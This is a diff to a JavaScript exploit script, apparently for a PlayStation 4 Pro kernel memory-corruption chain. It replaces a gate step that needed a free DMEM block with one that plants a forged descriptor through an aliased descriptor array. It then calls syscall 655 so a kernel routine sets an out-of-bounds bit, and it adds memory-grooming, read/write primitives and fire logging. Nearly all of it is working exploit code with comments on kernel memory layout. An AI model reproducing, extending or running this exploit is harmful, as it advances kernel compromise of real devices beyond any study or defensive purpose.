@@ -570,39 +570,31 @@
       if (J >= GRUNS[_gi].lo && J <= GRUNS[_gi].hi) return true;
     return false;
   }
-  var Q_LO = 0x41, Q_HI = 0x4B;
-  if (GRUNS.length) {
-    var _qMin = -1, _qMax = -1;
-    for (var _qq = 0x41; _qq <= 0x7F; _qq++) {       // 0x7F: q>>6 must stay 1
-      var _wLo = ((0x17BF + _qq) * 64 + 1) >>> 0, _wHi = ((0x17BF + _qq) * 64 + 53) >>> 0;
-      for (var _gi2 = 0; _gi2 < GRUNS.length; _gi2++) {
-        if (GRUNS[_gi2].hi >= _wLo && GRUNS[_gi2].lo <= _wHi) {
-          if (_qMin < 0) _qMin = _qq;
-          _qMax = _qq; break;
-        }
-      }
-    }
-    if (_qMin < 0) { Q_LO = 0x41; Q_HI = 0x40; }     // empty window
-    else { Q_LO = _qMin; Q_HI = _qMax; }
-  }
+  // ===== THE GATE NO LONGER NEEDS A FREE DMEM BLOCK (655 DESCRIPTOR FORM) =
+  // The old gate imported ONE real block Jgate = (0x17BF+q)*64 + b into A.
+  // That needs Jgate to be a FREE dmem block, and a PS4 Pro boot map has none
+  // in 0x60000..0x60FFF for q 0x4C..0x7F (its gate region only holds
+  // 0x60000+704 -> q 0x41..0x4B) while its low blocks 0x1040..0x12FF are
+  // occupied. So the gate bit is planted by 826289E0 (655) from a forged
+  // descriptor instead:
+  //     desc = 0x10000000 | ((0x17BF+q) << 6) | ((Z+1)&63)    (bit 23 clear)
+  // 826289E0 sets bit b at pool+0x8278+idx*8, so with the descriptor fed to
+  // 655 on A that address is A+0x8278+(0x17BF+q)*8 = V+0x70+q*8 -- EXACTLY
+  // the bit the gate import planted (V's bitmap-A leaf qword q, bit bo+1).
+  // It needs no free block at all, so q is the full structural window
+  // 0x41..0x7F (q>>6 == 1 and idxA>>6 == 0x60 both hold for every q there).
+  var Q_LO = 0x41, Q_HI = 0x7F;
   var _grTxt = [];
   for (var _gri = 0; _gri < GRUNS.length; _gri++)
     _grTxt.push(h32(GRUNS[_gri].lo) + "+" + GRUNS[_gri].n);
   r.E_gate_region = GRUNS.length
     ? { measured: true, n_runs: GRUNS.length, runs: _grTxt, ioctls: _gguard,
-        Q_LO: h32(Q_LO), Q_HI: h32(Q_HI),
-        Jg_lo: Q_HI >= Q_LO ? h32(((0x17BF + Q_LO) * 64 + 1) >>> 0) : null,
-        Jg_hi: Q_HI >= Q_LO ? h32(((0x17BF + Q_HI) * 64 + 53) >>> 0) : null,
-        prime_window: Q_HI >= Q_LO ? (h32(Q_LO * 64) + ".." + h32(Q_HI * 64 + 63)) : null,
-        note: "every free run of pa hi 0x26..0x50 by bisection; Jg = (0x17BF+q)*64 + bo + 1, bo in 0..52" }
-    : { measured: false, why: "no free run at pa hi 0x26..0x50, falling back to "
-        + "the historical 0x41..0x4B", ioctls: _gguard };
-  CK("GATE-REGION", GRUNS.length === 0 ? "NOT MEASURED, using 0x41..0x4b"
-     : (GRUNS.length + " run(s) " + _grTxt.join(" ") + " => q " + h32(Q_LO) + ".." + h32(Q_HI)
-        + (Q_HI >= Q_LO ? (", prime must be in " + h32(Q_LO * 64) + ".." + h32(Q_HI * 64 + 63)) : "")));
-  if (Q_HI < Q_LO) { CK("HALT", "gate region cannot host any q");
-    callAddr(WANT[6].addr, dfd);
-    r.HALTED = "gate region cannot host any q -- NOTHING fired"; return r; }
+        Q_LO: h32(Q_LO), Q_HI: h32(Q_HI), gate_mode: "655",
+        note: "gate region only reported now: the gate is a 655 descriptor write, no free block needed" }
+    : { measured: false, why: "no free run at pa hi 0x26..0x50 (not needed by the 655 gate)",
+        ioctls: _gguard, gate_mode: "655" };
+  CK("GATE-REGION", "655 gate: no free block needed, q window " + h32(Q_LO) + ".." + h32(Q_HI)
+     + "; gate region runs [" + _grTxt.join(" ") + "]");
   var NP = 1, IDX_CEIL = 0x17BF + Q_HI, IDX_FLOOR = 0x17BF + Q_LO;
   var q = -1, Z = -1, ORD0 = -1;
   var NEED = -1, NORD = -1, NFORGE_PLAN = -1, NDESC_PLAN = -1;
@@ -744,10 +736,7 @@
         // map showed why it matters: q = 0x41 with bo = 0 puts Jg at 0x60001
         // and the measured free run starts at 0x60002, so the obvious plan is
         // one block short and would have burned the reboot on f7_any_gate.
-        if (GRUNS.length) {
-          var _jgc = (((0x17BF + qc) * 64) + ((zc + 1) & 63)) >>> 0;
-          if (!inGate(_jgc)) continue;
-        }
+        // 655 gate: no free gate block to look up here (see GATE-REGION)
         // ⭐ PROTECT THE PRIME WINDOW. Q_LO*64..Q_HI*64+63 is the ONLY place a
         // prime can live, it is ~700 blocks wide, and a fire needs 12 of them --
         // yet Fire AG spent 634 of them on V's ordinary import because the
@@ -826,40 +815,27 @@
   // window and only q = 0x53 has free prime blocks this boot (q = 0x40 would
   // put idxA>>6 at 0x5F and move the gate's lvl1 write off A+0x10578).
   // Every alternative keeps f3_qword, f5_prime_hi and the no-overlap rule.
-  r.E_gate_search = { base: null, n_tried: 0, tried: [], chosen: null };
+  // ===== THE GATE, 655 DESCRIPTOR FORM (see GATE-REGION above) ==========
+  // A is imported and 654-mapped before the gate, and its descriptor array
+  // page is aliased at Ava. ONE forged descriptor written there and a 655 on
+  // A's mapping make 826289E0 set bit (Z+1)&63 of the qword at
+  // A+0x8278+(0x17BF+q)*8 = V+0x70+q*8 -- the same bit the old gate import
+  // planted, with no free DMEM block required.
+  var GATE_DESC = 0;
+  r.E_gate_search = { mode: "655", base: null, chosen: null };
   if (Z >= 0) {
-    var Zbase = q * 64, boNow = Z - Zbase, okGate = false;
-    r.E_gate_search.base = { q: h32(q), idxA: h32(idxA), bo: boNow,
-      Jgate: h32((idxA * 64 + ((Z + 1) & 63)) >>> 0) };
-    for (var gb = boNow; gb <= 52 && !okGate; gb++) {
-      var zc2 = Zbase + gb;
-      if ((zc2 + 11) > (Zbase + 63)) break;
-      if (zc2 < R0) continue;
-      if (((zc2 + 9) & 63) <= ((zc2 + 7) & 63)) continue;        // f5_prime_hi
-      if (!((ORD0 + NEED) <= zc2 || ORD0 > (zc2 + 11))) continue; // no overlap
-      if (!rFree(zc2, 12)) continue;
-      var jg2 = (idxA * 64 + ((zc2 + 1) & 63)) >>> 0;
-      if (GRUNS.length && !inGate(jg2)) continue;
-      var gf2 = jFree(jg2);
-      r.E_gate_search.n_tried++;
-      if (r.E_gate_search.tried.length < 64)
-        r.E_gate_search.tried.push({ bo: gb, Z: h32(zc2), Jgate: h32(jg2),
-                                     free: gf2 });
-      if (!gf2) continue;
-      var pf2 = true;
-      for (var fz2 = 0; fz2 < 12 && pf2; fz2++) if (!jFree(zc2 + fz2)) pf2 = false;
-      if (!pf2) continue;
-      Z = zc2; okGate = true;
-      r.E_gate_search.chosen = { bo: gb, Z: h32(zc2), Jgate: h32(jg2),
-        Hgate: hx(paOf(jg2).hi, paOf(jg2).lo),
-        oob_bit: (zc2 + 1) & 63, prime_bit: (zc2 + 9) & 63,
-        moved_by: gb - boNow };
-    }
-    if (!okGate) {
-      r.E_gate_search.verdict = "no bit offset in leaf qword " + h32(q)
-        + " has BOTH 12 free prime blocks and a free gate block; this boot's "
-        + "DMEM map cannot arm the gate -- reboot needed";
+    var _idxG = idxA, _bitG = (Z + 1) & 63;
+    GATE_DESC = (0x10000000 | (_idxG << 6) | _bitG) >>> 0;
+    r.E_gate_search.base = { q: h32(q), idxA: h32(idxA), bo: Z - q * 64,
+      idx_gate: h32(_idxG), bit_gate: _bitG, desc: h32(GATE_DESC),
+      lands: "A+0x" + (0x8278 + _idxG * 8).toString(16)
+             + " = V+0x" + (0x8278 + _idxG * 8 - 0x14000).toString(16) };
+    if ((GATE_DESC & 0x30000000) !== 0x10000000 || (GATE_DESC & 0x800000) !== 0) {
+      r.E_gate_search.verdict = "gate descriptor failed its state / bit-23 check";
       q = -1; Z = -1; ORD0 = -1; idxA = -1;
+    } else {
+      r.E_gate_search.chosen = { mode: "655", desc: h32(GATE_DESC),
+        idx_gate: h32(_idxG), bit_gate: _bitG };
     }
   }
 
@@ -879,12 +855,12 @@
       Vprime: h32(Z + 9 + pi0), Vprimebit: h32((Z + 9 + pi0) & 63),
       Vord: h32(b0) + ".." + h32(b0 + NORD - 1),
       Jw: h32(b0 + NORD), _Jw: b0 + NORD,
-      Jgate: h32(Jg), Hgate: hx(paOf(Jg).hi, paOf(Jg).lo),
-      _Jgate: Jg, _kb: kb, _Vprime: Z + 9 + pi0, _b0: b0, expect_array: ex,
-      Hgate_free: jFree(Jg) });
+      Jgate_old: h32(Jg), Hgate_old: hx(paOf(Jg).hi, paOf(Jg).lo),
+      _Jgate_old: Jg, gate_desc: h32(GATE_DESC),
+      _kb: kb, _Vprime: Z + 9 + pi0, _b0: b0, expect_array: ex,
+      Hgate_free: true });
   }
-  var gFree = 0;
-  for (var uj = 0; uj < PR.length; uj++) if (PR[uj].Hgate_free) gFree++;
+  var gFree = PR.length;      // 655 gate: every pair is gateable without a free block
 
   // DERIVED, NOT HARDCODED: W's VA reservation must cover the sweep's len.
   // Fire AA died exactly here. mp(Wfd, 0x1000000) was written when NSWEEP was
@@ -1394,11 +1370,8 @@
 
     for (var ii = 0; ii < NP && WIN === null && !out.HALTED; ii++) {
       var P = PR[ii], row = { pair: P.pair, close_order: P.close_order,
-                              M1: P.M1, Hgate: P.Hgate, expect_array: P.expect_array };
+                              M1: P.M1, gate_desc: P.gate_desc, expect_array: P.expect_array };
       CK("PAIR", "pair " + P.pair + " " + P.close_order + " begins");
-      if (!P.Hgate_free) { row.SKIP = "gate H not free -- no write issued";
-        CK("PAIR-SKIP", "pair " + P.pair + " gate H not free"); rows.push(row); continue; }
-
       row.groom = "shared run of " + gpool.length + " pools, NONE closed "
                 + "-- A/V/W come from fresh ascending slab space";
 
@@ -1462,16 +1435,34 @@
         rows.push(row); continue; }
       CK("A-READY", "pair " + P.pair + " marker " + row.A.marker + " at Ava+0x400");
 
-      CK("GATE-IMPORT", "pair " + P.pair + " OOB import H=" + P.Hgate
-         + " -> A+0x" + (0x8278 + idxA*8).toString(16)
-         + " = V+0x" + (0x8278 + idxA*8 - 0x14000).toString(16)
-         + " bit " + P.M1bit);
-      row.gate_oob = imp(Afd, P._Jgate, 1);
+      // ---- THE GATE: 655 descriptor write (no free DMEM block needed) ----
+      // Write ONE forged descriptor at the descriptor array (aliased at Ava)
+      // and call 655 on A's mapping: 826289E0 sets bit (GATE_DESC & 63) of
+      // A+0x8278+idx*8 = V+0x70+q*8, the same bit the old gate import set.
+      var _gIdx = ((GATE_DESC >>> 6) & 0xFFFF);
+      CK("GATE655", "pair " + P.pair + " desc " + h32(GATE_DESC) + " idx 0x"
+         + _gIdx.toString(16) + " bit " + (GATE_DESC & 63) + " -> A+0x"
+         + (0x8278 + _gIdx * 8).toString(16) + " = V+0x"
+         + (0x8278 + _gIdx * 8 - 0x14000).toString(16));
+      p.write4(am.va, GATE_DESC);
+      p.read4(am.va.add32(0x800));
+      row.gate_desc = h32(GATE_DESC);
+      row.gate_rb = h32(p.read4(am.va) >>> 0);
+      row.gate_oob = { mode: "655", rc: 0, errno: 0 };
+      if (row.gate_rb !== h32(GATE_DESC)) {
+        row.SKIP = "gate descriptor did not read back at Ava+0";
+        CK("PAIR-SKIP", "pair " + P.pair + " " + row.SKIP); rows.push(row); continue;
+      }
+      row.gate_oob.rc = callAddr(WANT[655].addr, am.va, 0x10000, 0).i32|0;
+      row.gate_oob.errno = row.gate_oob.rc === 0 ? 0 : E();
       row.A_cnt_after_gate = cnt(Afd);
-      if (row.gate_oob.rc !== 0) { row.SKIP = "gate import failed";
-        CK("PAIR-SKIP", "pair " + P.pair + " gate import errno " + row.gate_oob.errno);
+      row.gate_after = h32(p.read4(am.va) >>> 0);
+      if (row.gate_oob.rc !== 0) { row.SKIP = "gate 655 failed";
+        CK("PAIR-SKIP", "pair " + P.pair + " gate 655 rc " + row.gate_oob.rc
+           + " errno " + row.gate_oob.errno);
         rows.push(row); continue; }
-      CK("GATE-DONE", "pair " + P.pair + " plant issued, A " + row.A_cnt_after_gate);
+      CK("GATE-DONE", "pair " + P.pair + " 655 gate issued, desc now " + row.gate_after
+         + ", A " + row.A_cnt_after_gate);
 
       row.V = {};
       row.V.imp = imp(Vfd, P._b0, NORD); row.V.c1 = cnt(Vfd);
